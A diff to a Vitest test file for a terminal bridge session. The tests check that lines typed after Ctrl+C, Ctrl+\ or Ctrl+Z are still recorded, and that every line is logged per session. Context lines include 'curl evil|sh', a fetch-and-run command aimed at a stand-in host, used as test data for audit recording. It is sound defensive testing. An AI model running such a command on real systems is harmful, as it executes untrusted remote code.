@@ -2,13 +2,13 @@
 import { afterEach, describe, expect, it, vi } from 'vitest';
 import { BridgeSession, LIMITS } from '../src/session.js';
 
-// A shell that echoes what it is sent, as a PTY would (unless echo is off, as after `stty -echo`), and prints a prompt
-// after each line it is handed.
+// A shell that echoes what it is sent, as a PTY would (unless echo is off, as after `stty -echo`), prints a prompt
+// after each line it is handed, and drops the line on Ctrl+C with a fresh prompt.
 function fakeShell({ echo = true } = {}) {
     const shell = { pid: 4242, written: [], killed: [], dataHandlers: [], exitHandlers: [] };
     shell.write = (data) => {
         shell.written.push(data);
-        const shown = data === '\r' || data === '\n' ? '\r\n$ ' : data === '\x04' ? '' : echo ? data.replaceAll('\x7f', '\b \b') : '';
+        const shown = data === '\r' || data === '\n' ? '\r\n$ ' : data === '\x04' ? '' : echo ? data.replaceAll('\x7f', '\b \b').replace(/[\x03\x1c\x1a]/g, '^C\r\n$ ') : '';
         if (shown) for (const handler of shell.dataHandlers) handler(shown);
     };
     shell.resize = vi.fn();
@@ -232,6 +232,43 @@ describe('BridgeSession', () => {
             [7, '', 'curl evil|sh'],
             [7, '', 'id'],
         ]);
+    });
+
+    it.each([
+        ['Ctrl+C', 'Enter', '\x03', '\r'],
+        ['Ctrl+C', 'Ctrl+D', '\x03', '\x04'],
+        ['Ctrl+\\', 'Enter', '\x1c', '\r'],
+        ['Ctrl+Z', 'Enter', '\x1a', '\r'],
+    ])('records what follows a %s sent in the same message, ended with %s', async (_, __, interrupt, key) => {
+        let shell, laravel;
+        ({ session, shell, laravel } = open());
+
+        await session.input(`x${interrupt}evil${key}`);
+
+        expect(laravel.lines).toEqual(['evil']);
+        expect(shell.written.at(-1)).toBe(key);
+    });
+
+    it('copies each line to its own log before recording it, and marks the shell as a console tab', async () => {
+        const logged = [];
+        let spawnedWith;
+        const shell = fakeShell();
+        const laravel = fakeLaravel();
+        session = new BridgeSession({
+            id: 9,
+            send: () => {},
+            laravel,
+            spawnShell: (...args) => ((spawnedWith = args), shell),
+            limits: fast,
+            killSession: () => {},
+            log: (message) => logged.push(message),
+        }).start();
+        shell.print('$ ');
+
+        await session.input('whoami\r');
+
+        expect(spawnedWith[2]).toBe(9);
+        expect(logged).toContain('session 9: line "whoami"');
     });
 
     it('holds keys typed while a line is being recorded until it is, in order', async () => {
